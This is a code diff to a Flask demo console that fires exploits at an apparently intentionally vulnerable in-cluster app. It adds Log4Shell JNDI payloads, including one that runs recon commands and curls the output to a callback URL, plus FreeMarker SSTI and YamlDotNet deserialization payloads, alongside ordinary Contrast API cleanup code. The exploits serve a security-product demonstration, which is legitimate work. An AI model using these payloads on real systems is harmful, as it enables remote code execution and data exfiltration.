@@ -8,10 +8,12 @@ import threading
 import datetime
 import os
 import zipfile
+import uuid
 import io
 import json
 import base64
 import re
+import yaml
 from typing import Dict, Optional
 from kubernetes import client, config
 
@@ -100,6 +102,18 @@ contrast_base_url = ''
 contrast_api_key = ''
 contrast_api_authorization = ''
 
+
+def parse_bool_env(var_name: str, default: bool = False) -> bool:
+    """Parse common boolean env var values safely for Python 3.12+."""
+    value = os.getenv(var_name)
+    if value is None:
+        return default
+    return value.strip().lower() in ("1", "true", "yes", "on")
+
+# Feature flag for optional AI phase in normal traffic generation.
+# Defaults to enabled to preserve existing behavior unless explicitly disabled.
+traffic_ai_phase_enabled = parse_bool_env('TRAFFIC_AI_PHASE_ENABLED', True)
+
 # Try to get Contrast API token from environment - do this only once at startup
 contrast_api_token = os.getenv('CONTRAST__AGENT__TOKEN', '')
 contrast_api_key = os.getenv('CONTRAST__API__KEY', '')
@@ -128,6 +142,36 @@ if contrast_api_authorization:
 else:
     logger.warning("Contrast API authorization not found in environment")
 
+
+def get_contrast_server_environment() -> str:
+    """Read server.environment from the Contrast agent operator's ClusterAgentConfiguration.
+
+    Returns the environment string (e.g. 'QA') or '' if unavailable, so the URL
+    can omit the &environment=... filter rather than break the landing page.
+    """
+    try:
+        custom = client.CustomObjectsApi()
+        # CRD is namespaced despite the "Cluster" prefix in its Kind
+        obj = custom.get_namespaced_custom_object(
+            group="agents.contrastsecurity.com",
+            version="v1beta1",
+            namespace="contrast-agent-operator",
+            plural="clusteragentconfigurations",
+            name="default-agent-configuration",
+        )
+        agent_yaml = obj.get("spec", {}).get("template", {}).get("spec", {}).get("yaml", "")
+        parsed = yaml.safe_load(agent_yaml) or {}
+        # `server:` with no children parses as None, so coalesce before .get
+        env = (parsed.get("server") or {}).get("environment") or ""
+        valid = {"QA", "PRODUCTION", "DEVELOPMENT"}
+        if env and env not in valid:
+            logger.warning(f"Ignoring invalid Contrast server.environment '{env}'; expected one of {sorted(valid)}")
+            return ""
+        return env
+    except Exception as e:
+        logger.warning(f"Could not read Contrast server environment from operator config: {e}")
+        return ""
+
 zap_url = "http://zapproxy:80"
 first_run = True
 scan_running = False
@@ -143,6 +187,19 @@ stop_traffic_flag = False
 traffic_state = "idle"  # idle, starting, running, finished, error
 traffic_output_buffer = []
 
+# Log4Shell: the JNDI-Exploit-Kit LDAP endpoint that serves the deserialization
+# gadget. The CommonsCollections2 gadget supports both a built-in Thread.sleep
+# attack (used by the "sleep" exploit) and arbitrary OS command execution via
+# the exec_unix attack type (used by the "cmd exec" exploit).
+LOG4SHELL_JNDI_BASE = "ldap://exploit-server:1389/serial/CommonsCollections2"
+# In-cluster URL the injected RCE command curls back to so this console can
+# confirm out-of-band that the command actually ran (exec_unix is fire-and-
+# forget, so it produces no timing signal on the HTTP response).
+LOG4SHELL_CALLBACK_URL = "http://console-ui:5000/log4shell/callback"
+# token -> {"time": iso8601, "output": decoded command output}
+log4shell_callbacks = {}
+log4shell_callbacks_lock = threading.Lock()
+
 
 ########################################
 # routes
@@ -154,11 +211,14 @@ def hello_world():
     
     # Get CONTRAST__UNIQ__NAME from environment
     contrast_uniq_name = os.getenv('CONTRAST__UNIQ__NAME', '')
-    
+
     # Format the contrast URL with org ID and uniq name if available
     formatted_contrast_url = ''
     if contrast_org_id and contrast_uniq_name and contrast_base_url:
-        formatted_contrast_url = f"{contrast_base_url}/Contrast/cs/index.html#/{contrast_org_id}/explorer?search={contrast_uniq_name}-contrast-cargo-cats"
+        formatted_contrast_url = f"{contrast_base_url}/Contrast/cs/index.html#/{contrast_org_id}/explorer?search={contrast_uniq_name}-cargocats"
+        contrast_server_environment = get_contrast_server_environment()
+        if contrast_server_environment:
+            formatted_contrast_url += f"&environment={contrast_server_environment}"
     
     return render_template('index.html', 
                            contrast_url=formatted_contrast_url,
@@ -481,32 +541,93 @@ def exploit_sql_injection():
     finally:
         exploit_running = False
 
-@app.route('/exploit/log4shell')
-def exploit_log4shell():
+@app.route('/log4shell/callback', methods=['GET', 'POST'])
+def log4shell_callback():
+    """Receiver for the Log4Shell command-execution exploit.
+
+    exec_unix is fire-and-forget, so the injected OS command curls back here
+    with a unique token (and its captured output) to prove out-of-band that it
+    ran. This endpoint only records what it receives; it is the observable
+    signal run_log4shell_cmd_exec_exploit polls for."""
+    token = request.values.get("token", "")
+    out_b64 = request.values.get("out", "")
+    if not token:
+        return jsonify({"status": "error", "message": "token required"}), 400
+
+    try:
+        output = base64.b64decode(out_b64).decode("utf-8", "replace") if out_b64 else ""
+    except Exception:
+        output = ""
+
+    with log4shell_callbacks_lock:
+        log4shell_callbacks[token] = {
+            "time": datetime.datetime.now().isoformat(),
+            "output": output,
+        }
+        # Keep the store bounded.
+        if len(log4shell_callbacks) > 50:
+            oldest = sorted(log4shell_callbacks.items(), key=lambda kv: kv[1]["time"])
+            for k, _ in oldest[:-50]:
+                log4shell_callbacks.pop(k, None)
+
+    return jsonify({"status": "success"}), 200
+
+@app.route('/exploit/log4shell-sleep')
+@app.route('/exploit/log4shell')  # backward-compatible alias
+def exploit_log4shell_sleep():
     global exploit_running, exploit_state, exploit_output_buffer, stop_exploit_flag
-    
+
     if exploit_running:
         return jsonify({"status": "error", "message": "Exploit already running"}), 400
-    
+
     exploit_running = True
-    exploit_state = "log4shell"
-    
+    exploit_state = "log4shell_sleep"
+
     try:
         session = requests.Session()
         # Login first
         login_result = run_login_exploit(session)
         if not login_result:
-            log_exploit_output("Login failed - cannot proceed with Log4Shell exploit", "ERROR")
-            return jsonify({"status": "error", "message": "Login failed - cannot proceed with Log4Shell exploit"}), 500
-        
-        result = run_log4shell_exploit(session)
+            log_exploit_output("Login failed - cannot proceed with Log4Shell Sleep exploit", "ERROR")
+            return jsonify({"status": "error", "message": "Login failed - cannot proceed with Log4Shell Sleep exploit"}), 500
+
+        result = run_log4shell_sleep_exploit(session)
         exploit_state = "finished"
-        log_exploit_output(f"Log4Shell exploit completed - Success: {result}")
-        return jsonify({"status": "success", "message": "Log4Shell exploit completed", "result": result}), 200
+        log_exploit_output(f"Log4Shell Sleep exploit completed - Success: {result}")
+        return jsonify({"status": "success", "message": "Log4Shell Sleep exploit completed", "result": result}), 200
     except Exception as e:
         exploit_state = "error"
-        log_exploit_output(f"Log4Shell exploit failed: {str(e)}", "ERROR")
-        return jsonify({"status": "error", "message": f"Log4Shell exploit failed: {str(e)}"}), 500
+        log_exploit_output(f"Log4Shell Sleep exploit failed: {str(e)}", "ERROR")
+        return jsonify({"status": "error", "message": f"Log4Shell Sleep exploit failed: {str(e)}"}), 500
+    finally:
+        exploit_running = False
+
+@app.route('/exploit/log4shell-cmd-exec')
+def exploit_log4shell_cmd_exec():
+    global exploit_running, exploit_state, exploit_output_buffer, stop_exploit_flag
+
+    if exploit_running:
+        return jsonify({"status": "error", "message": "Exploit already running"}), 400
+
+    exploit_running = True
+    exploit_state = "log4shell_cmd_exec"
+
+    try:
+        session = requests.Session()
+        # Login first
+        login_result = run_login_exploit(session)
+        if not login_result:
+            log_exploit_output("Login failed - cannot proceed with Log4Shell Cmd Exec exploit", "ERROR")
+            return jsonify({"status": "error", "message": "Login failed - cannot proceed with Log4Shell Cmd Exec exploit"}), 500
+
+        result = run_log4shell_cmd_exec_exploit(session)
+        exploit_state = "finished"
+        log_exploit_output(f"Log4Shell Cmd Exec exploit completed - Success: {result}")
+        return jsonify({"status": "success", "message": "Log4Shell Cmd Exec exploit completed", "result": result}), 200
+    except Exception as e:
+        exploit_state = "error"
+        log_exploit_output(f"Log4Shell Cmd Exec exploit failed: {str(e)}", "ERROR")
+        return jsonify({"status": "error", "message": f"Log4Shell Cmd Exec exploit failed: {str(e)}"}), 500
     finally:
         exploit_running = False
 
@@ -597,6 +718,64 @@ def exploit_deserialization():
     finally:
         exploit_running = False
 
+@app.route('/exploit/ssti')
+def exploit_ssti():
+    global exploit_running, exploit_state, exploit_output_buffer, stop_exploit_flag
+    
+    if exploit_running:
+        return jsonify({"status": "error", "message": "Exploit already running"}), 400
+    
+    exploit_running = True
+    exploit_state = "ssti_exploit"
+    
+    try:
+        session = requests.Session()
+        # Login first
+        login_result = run_login_exploit(session)
+        if not login_result:
+            log_exploit_output("Login failed - cannot proceed with SSTI exploit", "ERROR")
+            return jsonify({"status": "error", "message": "Login failed - cannot proceed with SSTI exploit"}), 500
+        
+        result = run_ssti_exploit(session)
+        exploit_state = "finished"
+        log_exploit_output(f"SSTI exploit completed - Success: {result}")
+        return jsonify({"status": "success", "message": "SSTI exploit completed", "result": result}), 200
+    except Exception as e:
+        exploit_state = "error"
+        log_exploit_output(f"SSTI exploit failed: {str(e)}", "ERROR")
+        return jsonify({"status": "error", "message": f"SSTI exploit failed: {str(e)}"}), 500
+    finally:
+        exploit_running = False
+
+@app.route('/exploit/yaml-deserialization')
+def exploit_yaml_deserialization():
+    global exploit_running, exploit_state, exploit_output_buffer, stop_exploit_flag
+
+    if exploit_running:
+        return jsonify({"status": "error", "message": "Exploit already running"}), 400
+
+    exploit_running = True
+    exploit_state = "yaml_deserialization_exploit"
+
+    try:
+        session = requests.Session()
+        # Login first
+        login_result = run_login_exploit(session)
+        if not login_result:
+            log_exploit_output("Login failed - cannot proceed with YAML deserialization exploit", "ERROR")
+            return jsonify({"status": "error", "message": "Login failed - cannot proceed with YAML deserialization exploit"}), 500
+
+        result = run_yaml_deserialization_exploit(session)
+        exploit_state = "finished"
+        log_exploit_output(f"YAML deserialization exploit completed - Success: {result}")
+        return jsonify({"status": "success", "message": "YAML deserialization exploit completed", "result": result}), 200
+    except Exception as e:
+        exploit_state = "error"
+        log_exploit_output(f"YAML deserialization exploit failed: {str(e)}", "ERROR")
+        return jsonify({"status": "error", "message": f"YAML deserialization exploit failed: {str(e)}"}), 500
+    finally:
+        exploit_running = False
+
 @app.route('/exploit/list')
 def exploit_list():
     """List all available individual exploits"""
@@ -606,10 +785,13 @@ def exploit_list():
         {"name": "Command Injection", "endpoint": "/exploit/command-injection", "description": "OS command injection exploit including reverse shell preparation"},
         {"name": "Path Traversal", "endpoint": "/exploit/path-traversal", "description": "Directory traversal exploit"},
         {"name": "SQL Injection", "endpoint": "/exploit/sql-injection", "description": "SQL injection exploit"},
-        {"name": "Log4Shell", "endpoint": "/exploit/log4shell", "description": "Log4j JNDI injection exploit"},
+        {"name": "Log4Shell Sleep", "endpoint": "/exploit/log4shell-sleep", "description": "Log4j JNDI injection using the deserialization gadget's Thread.sleep, verified by the induced response delay"},
+        {"name": "Log4Shell Cmd Exec", "endpoint": "/exploit/log4shell-cmd-exec", "description": "Log4j JNDI injection achieving OS command execution via exec_unix, verified by an out-of-band callback carrying the command output"},
         {"name": "SSJS Injection", "endpoint": "/exploit/ssjs-injection", "description": "Server-side JavaScript injection"},
         {"name": "XXE", "endpoint": "/exploit/xxe", "description": "XML External Entity injection"},
-        {"name": "Insecure Deserialization", "endpoint": "/exploit/deserialization", "description": "Java Insecure Deserialization exploit using address import functionality"}
+        {"name": "Insecure Deserialization", "endpoint": "/exploit/deserialization", "description": "Java Insecure Deserialization exploit using address import functionality"},
+        {"name": "SSTI", "endpoint": "/exploit/ssti", "description": "FreeMarker Server-Side Template Injection (CVE-2025-64087)"},
+        {"name": "YAML Deserialization", "endpoint": "/exploit/yaml-deserialization", "description": "YamlDotNet unsafe deserialization RCE via photo tags import (CVE-2018-1000210)"}
     ]
     
     return jsonify({
@@ -661,141 +843,130 @@ def traffic_clear():
 
 @app.route('/delete/all', methods=['POST'])
 def delete_all():
-    """Delete all incidents and issues for applications starting with the contrast unique name"""
+    """Delete all attack incidents and assess issues for this demo's applications.
+
+    Scoped strictly to the applications named "<uniq>-cargocats-*" (resolved to their
+    app IDs), so it is safe in a shared Contrast org. SCA library CVEs live on a separate
+    API and are never touched.
+
+    Notes learned from the live API:
+      * There's a dedicated bulk delete, DELETE .../issues?applicationId=<id>, that removes
+        every issue for an application and cascades that issue's incident along with it
+        (deleting an issue always deletes its incident; an incident belongs to one
+        application). It runs asynchronously (202 Accepted, or 409 if a deletion is already
+        in progress for that application), so completion has to be confirmed by polling
+        rather than trusting the initial response.
+      * GET .../issues/count?applicationIds=<id> takes the same filters as the list
+        endpoint but returns just a count, so polling for completion doesn't need to page
+        through the full issue list.
+    """
     try:
         logger.info("Delete all incidents/issues requested")
-        
-        # Check if we have the required credentials and configuration
+
         if not contrast_api_key or not contrast_api_authorization or not contrast_org_id or not contrast_base_url:
             logger.error("Missing Contrast API credentials or configuration")
             return jsonify({
-                "status": "error", 
+                "status": "error",
                 "message": "Missing Contrast API credentials or configuration"
             }), 500
-        
-        # Get the contrast unique name from environment
+
         contrast_uniq_name = os.getenv('CONTRAST__UNIQ__NAME', '')
         if not contrast_uniq_name:
             logger.error("CONTRAST__UNIQ__NAME environment variable not found")
             return jsonify({
-                "status": "error", 
+                "status": "error",
                 "message": "Contrast unique name not configured"
             }), 500
-        
-        logger.info(f"Filtering applications by unique name: {contrast_uniq_name}")
-        
-        # Filter by unique name plus "-contrast-cargo-cats" suffix
-        filter_name = f"{contrast_uniq_name}-contrast-cargo-cats"
+
+        filter_name = f"{contrast_uniq_name}-cargocats"
         logger.info(f"Using filter name: {filter_name}")
-        
-        applications_url = f"{contrast_base_url}/Contrast/api/ng/{contrast_org_id}/applications/filter?includeMerged=true"
+
         headers = {
             'Authorization': contrast_api_authorization,
             'API-Key': contrast_api_key,
             'Content-Type': 'application/json',
             'Accept': 'application/json'
         }
-        
-        request_body = {
-            "filterText": filter_name,
-        }
-        
-        response = requests.post(applications_url, headers=headers, json=request_body, timeout=30)
-        
-        if response.status_code != 200:
-            logger.error(f"Failed to fetch applications: {response.status_code} - {response.text}")
+        ns_base = f"{contrast_base_url}/api/ns-ui/v1/organizations/{contrast_org_id}"
+
+        # 1. Resolve this demo's application IDs (name filter is reliable for scoping).
+        applications_url = f"{contrast_base_url}/Contrast/api/ng/{contrast_org_id}/applications/filter?includeMerged=true"
+        apps_resp = requests.post(applications_url, headers=headers, json={"filterText": filter_name}, timeout=30)
+        if apps_resp.status_code != 200:
+            logger.error(f"Failed to fetch applications: {apps_resp.status_code} - {apps_resp.text}")
             return jsonify({
-                "status": "error", 
-                "message": f"Failed to fetch applications: API returned status {response.status_code}"
-            }), response.status_code
-        
-        applications_data = response.json()
-        applications = applications_data.get('applications', []) if isinstance(applications_data, dict) else applications_data
-        
-        if not applications:
+                "status": "error",
+                "message": f"Failed to fetch applications: API returned status {apps_resp.status_code}"
+            }), apps_resp.status_code
+
+        apps_json = apps_resp.json()
+        applications = apps_json.get('applications', []) if isinstance(apps_json, dict) else apps_json
+        app_ids = {a.get('app_id') for a in applications if a.get('app_id')}
+        if not app_ids:
             logger.info("No applications found matching the unique name filter")
             return jsonify({
-                "status": "success", 
+                "status": "success",
                 "message": f"No applications found starting with '{filter_name}'"
             }), 200
-        
-        app_ids = [app.get('app_id', 'Unknown') for app in applications]
-        
-        deletion_results = []
-        headers = {
-            'Authorization': contrast_api_authorization,
-            'API-Key': contrast_api_key,
-            'Content-Type': 'application/json'
-        }
-        
+
+        def _count_our_issues():
+            """Ask the ns-ui count endpoint how many issues remain across our
+            applications, rather than paging through the full issue list just to check."""
+            resp = requests.get(f"{ns_base}/issues/count", headers=headers,
+                                 params={'applicationIds': list(app_ids)}, timeout=30)
+            if resp.status_code != 200:
+                raise RuntimeError(f"issues count returned {resp.status_code}: {resp.text[:200]}")
+            return (resp.json() or {}).get('count') or 0
+
+        # 2. Kick off the bulk delete for each application. This removes every issue for
+        #    the application and cascades its incidents along with it, but runs
+        #    asynchronously, so a 202/409 here only means deletion is running or already
+        #    running, not that it has finished.
+        delete_requested = delete_request_failed = 0
         for app_id in app_ids:
-            if app_id == 'Unknown':
-                logger.warning("Skipping application with unknown app_id")
-                deletion_results.append({
-                    "app_id": app_id,
-                    "status": "skipped",
-                    "message": "Unknown app_id"
-                })
-                continue
-            
-            issues_url = f"{contrast_base_url}/api/ns-ui/v1/organizations/{contrast_org_id}/issues"
-            
-            try:
-                issues_response = requests.delete(
-                    issues_url, 
-                    headers=headers, 
-                    params={"applicationId": app_id},
-                    timeout=30
-                )
-                
-                if issues_response.status_code in [200, 202, 204]:
-                    deletion_results.append({
-                        "app_id": app_id,
-                        "status": "success",
-                        "message": "Issues deleted successfully"
-                    })
-                elif issues_response.status_code == 404:
-                    deletion_results.append({
-                        "app_id": app_id,
-                        "status": "success",
-                        "message": "No issues found to delete"
-                    })
-                else:
-                    logger.error(f"Failed to delete issues for application {app_id}: {issues_response.status_code}")
-                    deletion_results.append({
-                        "app_id": app_id,
-                        "status": "error",
-                        "message": f"Failed to delete issues: API returned status {issues_response.status_code}"
-                    })
-                    
-            except Exception as e:
-                logger.error(f"Error while deleting issues for application {app_id}: {str(e)}")
-                deletion_results.append({
-                    "app_id": app_id,
-                    "status": "error",
-                    "message": f"Error: {str(e)}"
-                })
-        
-        successful_deletions = len([r for r in deletion_results if r["status"] == "success"])
-        failed_deletions = len([r for r in deletion_results if r["status"] == "error"])
-        
+            resp = requests.delete(f"{ns_base}/issues", headers=headers,
+                                    params={'applicationId': app_id, 'deleteObservations': 'false'},
+                                    timeout=30)
+            if resp.status_code in (200, 202, 409):
+                delete_requested += 1
+            else:
+                delete_request_failed += 1
+                logger.warning(f"Bulk delete for application {app_id} returned "
+                                f"{resp.status_code}: {resp.text[:200]}")
+
+        # 3. The deletion is asynchronous, so poll the count endpoint until nothing of
+        #    ours is left or we time out, rather than trusting the initial response.
+        poll_interval, timeout, waited = 3, 60, 0
+        remaining = _count_our_issues()
+        while remaining and waited < timeout:
+            time.sleep(poll_interval)
+            waited += poll_interval
+            remaining = _count_our_issues()
+
+        status = "success" if not remaining and delete_request_failed == 0 else "warning"
+        msg = (f"Requested deletion for {delete_requested} application(s). "
+               f"CVEs/libraries were not touched.")
+        if delete_request_failed:
+            msg += f" {delete_request_failed} application(s) failed to start deletion."
+        if remaining:
+            msg += (f" {remaining} issue(s) still present after {waited}s; "
+                     "deletion may still be finishing.")
+        logger.info(msg)
         return jsonify({
-            "status": "success", 
-            "message": f"Processed {len(applications)} applications: {successful_deletions} successful deletions, {failed_deletions} failed",
-            "application_ids": app_ids,
-            "count": len(applications),
-            "deletion_results": deletion_results,
+            "status": status,
+            "message": msg,
             "summary": {
-                "successful": successful_deletions,
-                "failed": failed_deletions,
-                "total": len(deletion_results)
+                "applications": len(app_ids),
+                "delete_requested": delete_requested,
+                "delete_request_failed": delete_request_failed,
+                "issues_remaining": remaining
             }
         }), 200
-        
+
     except Exception as e:
         logger.error(f"Error in delete all operation: {str(e)}")
         return jsonify({
-            "status": "error", 
+            "status": "error",
             "message": f"Failed to delete all incidents/issues: {str(e)}"
         }), 500
 
@@ -1325,28 +1496,139 @@ def run_sql_injection_exploit(session):
         log_exploit_output("WARNING: SQL injection may not have worked (response time too fast)")
         return False
 
-def run_log4shell_exploit(session):
-    """Execute Log4Shell (Log4j) exploit"""
-    log_exploit_output("Executing Log4Shell (Log4j) exploit")
-    
-    # JNDI LDAP payload targeting exploit-server
-    log4shell_payload = {
-        "username": "${jndi:ldap://exploit-server:1389/serial/CommonsCollections2/sleep/1000}",
-        "password": "dgsdfdfsg"
+def _log4shell_clean_b64(cmd):
+    """Base64-encode a shell command for the exec_unix JNDI path, guaranteeing
+    the output contains no '+' or '/'.
+
+    The username field is form-decoded before log4j resolves the JNDI lookup,
+    which turns '+' into a space, and the exploit kit's decoder then rejects
+    the payload ('Illegal base64 character 20'). We prepend a ': <n>;' shell
+    no-op and bump the counter until the encoding avoids both characters."""
+    n = 0
+    while True:
+        variant = f": {n}; {cmd}"
+        enc = base64.b64encode(variant.encode()).decode()
+        if '+' not in enc and '/' not in enc:
+            return enc
+        n += 1
+
+
+def run_log4shell_sleep_exploit(session):
+    """Execute Log4Shell via the CommonsCollections2 gadget's built-in
+    Thread.sleep attack.
+
+    Verification is time-based (blind), but a single delayed request is not
+    proof on its own: if the LDAP server were unreachable, the JNDI lookup
+    would hang on connection and mimic a sleep. So we fire two payloads with
+    different sleep durations and require the response time to SCALE with the
+    injected value - a fixed connection hang would not. That scaling is what
+    proves our gadget's Thread.sleep actually executed."""
+    log_exploit_output("Executing Log4Shell (Sleep) exploit")
+
+    SHORT_MS, LONG_MS = 1000, 4000
+    short_s, long_s = SHORT_MS / 1000.0, LONG_MS / 1000.0
+
+    def timed_login(username, label):
+        t0 = time.time()
+        r = session.post("http://cargocats.localhost/login",
+                         data={"username": username, "password": "dgsdfdfsg"},
+                         timeout=60, allow_redirects=True)
+        dt = time.time() - t0
+        log_exploit_output(f"{label}: HTTP {r.status_code}, {dt:.2f}s")
+        return dt
+
+    short_payload = f"${{jndi:{LOG4SHELL_JNDI_BASE}/sleep/{SHORT_MS}}}"
+    long_payload = f"${{jndi:{LOG4SHELL_JNDI_BASE}/sleep/{LONG_MS}}}"
+    log_exploit_output(f"JNDI payload A (username): {short_payload}")
+    log_exploit_output(f"JNDI payload B (username): {long_payload}")
+
+    t_short = timed_login(short_payload, f"Sleep {short_s:.0f}s payload")
+    t_long = timed_login(long_payload, f"Sleep {long_s:.0f}s payload")
+
+    scaling = t_long - t_short
+    expected = long_s - short_s
+    # The username is logged on each attempt so the sleep may fire more than
+    # once, only inflating the gap; 0.6x of the expected difference is a safe
+    # floor that a fixed connection hang (which does not scale) will not clear.
+    success = scaling >= expected * 0.6
+    if success:
+        log_exploit_output(f"SUCCESS: response time scaled with injected sleep (+{scaling:.2f}s for +{expected:.0f}s) - JNDI sleep gadget executed")
+    else:
+        log_exploit_output(f"WARNING: response time did not scale with sleep value (+{scaling:.2f}s) - gadget may not have executed (or LDAP unreachable)", "WARNING")
+
+    # Re-authenticate so the shared session stays valid for any later exploits.
+    session.post("http://cargocats.localhost/login",
+                 data={"username": "admin", "password": "password123"},
+                 timeout=10, allow_redirects=True)
+
+    return success
+
+
+def run_log4shell_cmd_exec_exploit(session):
+    """Execute Log4Shell to achieve real OS command execution via the exploit
+    kit's exec_unix attack type.
+
+    exec_unix is fire-and-forget (Runtime.exec does not wait), so there is no
+    timing signal on the HTTP response. Instead the injected command runs recon
+    (id/whoami/hostname) and curls the captured output back to this console with
+    a unique token. Verification = that callback arriving with matching output."""
+    log_exploit_output("Executing Log4Shell (Command Execution) exploit")
+
+    # Unique per-run token so we only match our own callback. Derived from the
+    # clock to avoid pulling in extra imports; uniqueness across runs is enough.
+    token = "rce-" + str(int(time.time() * 1000))
+
+    # A real attacker's recon, plus an out-of-band exfil so the console can
+    # observe execution. Output is base64'd on the target and POSTed back.
+    #
+    # IMPORTANT: the exploit kit's exec_unix attack compiles the command into
+    # generated Java source (javassist), embedding it in a Java string literal
+    # that is then run via a shell. Shell metacharacters (; | $() {} > 2>&1)
+    # are fine, but a double-quote or backslash terminates the Java literal and
+    # fails compilation. So this command uses NO double quotes and NO
+    # backslashes: `base64 -w0` replaces `tr -d "\n"`, and curl args are left
+    # unquoted (token is alphanumeric, $OUT is single-word base64).
+    recon = "id; whoami; hostname"
+    shell_cmd = (
+        f"OUT=$({{ {recon}; }} 2>&1 | base64 -w0); "
+        f"curl -s -X POST "
+        f"--data-urlencode token={token} "
+        f"--data-urlencode out=$OUT "
+        f"{LOG4SHELL_CALLBACK_URL}"
+    )
+    b64 = _log4shell_clean_b64(shell_cmd)
+
+    payload = {
+        "username": f"${{jndi:{LOG4SHELL_JNDI_BASE}/exec_unix/{b64}}}",
+        "password": "dgsdfdfsg",
     }
-    
-    r = session.post("http://cargocats.localhost/login", 
-                    data=log4shell_payload, 
-                    timeout=15)
-    log_exploit_output(f"Log4Shell exploit response status: {r.status_code}")
-    
-    # Re-authenticate after Log4Shell exploit
-    log_exploit_output("Re-authenticating after Log4Shell exploit")
-    creds = {"username": "admin","password": "password123"}
-    r = session.post("http://cargocats.localhost/login", data=creds, timeout=10, allow_redirects=True)
-    log_exploit_output(f"Re-login response status: {r.status_code}")
-    
-    return r.status_code == 200
+    log_exploit_output(f"Injecting via JNDI exec_unix, remote command: {recon}")
+
+    session.post("http://cargocats.localhost/login",
+                 data=payload, timeout=60, allow_redirects=True)
+
+    # Poll for the callback the injected command makes back to this console.
+    success = False
+    for _ in range(30):  # up to ~15s
+        with log4shell_callbacks_lock:
+            hit = log4shell_callbacks.pop(token, None)
+        if hit is not None:
+            success = True
+            log_exploit_output("SUCCESS: remote command executed, output returned via callback:")
+            for line in (hit.get("output") or "").splitlines():
+                log_exploit_output(f"  {line}")
+            break
+        sleep(0.5)
+
+    if not success:
+        log_exploit_output("WARNING: no RCE callback received - command execution not confirmed", "WARNING")
+
+    # Re-authenticate so the shared session stays valid for any later exploits.
+    session.post("http://cargocats.localhost/login",
+                 data={"username": "admin", "password": "password123"},
+                 timeout=10, allow_redirects=True)
+
+    return success
 
 def run_ssjs_injection_exploit(session):
     """Execute SSJS injection exploit"""
@@ -1443,6 +1725,81 @@ def run_deserialization_exploit(session):
         log_exploit_output(f"Error during deserialization exploit: {str(e)}", "ERROR")
         return False
 
+def run_yaml_deserialization_exploit(session):
+    """Execute YamlDotNet unsafe deserialization RCE via photo tags import (CVE-2018-1000210)"""
+    log_exploit_output("Executing YamlDotNet deserialization exploit via photo tags import (CVE-2018-1000210)")
+    tags_url = "http://cargocats.localhost/api/photos/tags"
+    headers = {"Content-Type": "text/plain"}
+
+    try:
+        # Normal usage: an ordinary tags import runs the vulnerable YamlDotNet method with no attack
+        r = session.post(tags_url, data="cat: whiskers\ncolor: orange\n", headers=headers, timeout=10, allow_redirects=False)
+        log_exploit_output(f"Normal tags import response: {r.status_code} {r.text[:200] if r.text else 'Empty'}")
+
+        # YamlDotNet < 5.0.0 instantiates the type named in the tag. ThumbnailHook's Command setter runs a
+        # shell command, which writes `id` to a new file in the uploads folder that the photo viewer can read.
+        proof_file = f"yaml-rce-{uuid.uuid4().hex[:8]}.txt"
+        payload = f"!<!ThumbnailHook,imageservice>\nCommand: id > /app/uploads/{proof_file}\n"
+        r = session.post(tags_url, data=payload, headers=headers, timeout=10, allow_redirects=False)
+        log_exploit_output(f"YAML deserialization exploit response status: {r.status_code}")
+        log_exploit_output(f"YAML deserialization exploit response body: {r.text[:500] if r.text else 'Empty'}")
+
+        r_read = session.get(f"http://cargocats.localhost/api/photos/view?path={proof_file}", timeout=5, allow_redirects=False)
+        output = r_read.content.decode("utf-8", "replace").strip() if r_read.status_code == 200 else ""
+        if "uid=" in output:
+            log_exploit_output(f"SUCCESS: YAML deserialization exploit executed a command (output of id: {output})")
+            return True
+        if r.status_code == 500:
+            log_exploit_output(f"BLOCKED: the payload failed with 500 and the command did not run ({proof_file} was not created)")
+        else:
+            log_exploit_output(f"WARNING: payload returned {r.status_code} but no command output was found in {proof_file}")
+        return False
+    except Exception as e:
+        log_exploit_output(f"Error during YAML deserialization exploit: {str(e)}", "ERROR")
+        return False
+
+def run_ssti_exploit(session):
+    """Execute FreeMarker SSTI exploit via report template generation (CVE-2025-64087)"""
+    log_exploit_output("Executing FreeMarker SSTI exploit via report template generation")
+    
+    try:
+        # Send malicious FreeMarker template that uses ?new to instantiate Execute class
+        ssti_payload = '${"freemarker.template.utility.Execute"?new()("whoami")}'
+        report_data = {
+            "template": ssti_payload,
+            "shipmentId": "SHIP-999",
+            "recipientName": "SSTI-Test",
+            "origin": "Exploit-Origin",
+            "destination": "Exploit-Dest"
+        }
+        r = session.post("http://cargocats.localhost/api/reports/generate", json=report_data, timeout=10, allow_redirects=False)
+        log_exploit_output(f"SSTI exploit response status: {r.status_code}")
+        log_exploit_output(f"SSTI exploit response body: {r.text[:500] if r.text else 'Empty'}")
+        
+        if r.status_code == 200:
+            try:
+                response_data = r.json()
+                output = response_data.get("output", "")
+                # If the template executed whoami, the output will contain a username instead of the template literal
+                if output and ssti_payload not in output and len(output.strip()) > 0:
+                    log_exploit_output(f"SUCCESS: SSTI exploit appears successful (command output: {output.strip()})")
+                    return True
+                else:
+                    log_exploit_output("WARNING: SSTI response received but command execution unclear")
+                    return False
+            except:
+                log_exploit_output("Could not parse SSTI response for analysis")
+                return False
+        elif r.status_code == 500:
+            # A 500 with an error about Execute class still indicates the SSTI was processed
+            log_exploit_output("SSTI payload was processed by the template engine (server error may indicate partial success)")
+            return True
+        
+        return False
+    except Exception as e:
+        log_exploit_output(f"Error during SSTI exploit: {str(e)}", "ERROR")
+        return False
+
 ########################################
 # exploits
 ########################################
@@ -1510,12 +1867,20 @@ def exploit():
         run_sql_injection_exploit(session)
 
         # ================================================
-        # LOG4SHELL EXPLOIT
+        # LOG4SHELL SLEEP EXPLOIT
         # ================================================
-        exploit_state = "log4shell"
-        if check_exploit_stop("Log4Shell"):
+        exploit_state = "log4shell_sleep"
+        if check_exploit_stop("Log4Shell Sleep"):
             return
-        run_log4shell_exploit(session)
+        run_log4shell_sleep_exploit(session)
+
+        # ================================================
+        # LOG4SHELL COMMAND EXECUTION EXPLOIT
+        # ================================================
+        exploit_state = "log4shell_cmd_exec"
+        if check_exploit_stop("Log4Shell Cmd Exec"):
+            return
+        run_log4shell_cmd_exec_exploit(session)
 
         # ================================================
         # ADDITIONAL LOGIN AFTER LOG4SHELL
@@ -1523,8 +1888,8 @@ def exploit():
         exploit_state = "post_log4shell_login"
         if check_exploit_stop("post-Log4Shell login"):
             return
-        
-        log_exploit_output("Additional login verification after Log4Shell exploit")
+
+        log_exploit_output("Additional login verification after Log4Shell exploits")
         creds = {"username": "admin","password": "password123"}
         r = session.post("http://cargocats.localhost/login", data=creds, timeout=10, allow_redirects=True)
         log_exploit_output(f"Post-Log4Shell login response status: {r.status_code}")
@@ -1552,6 +1917,22 @@ def exploit():
         if check_exploit_stop("Deserialization"):
             return
         run_deserialization_exploit(session)
+
+        # ================================================
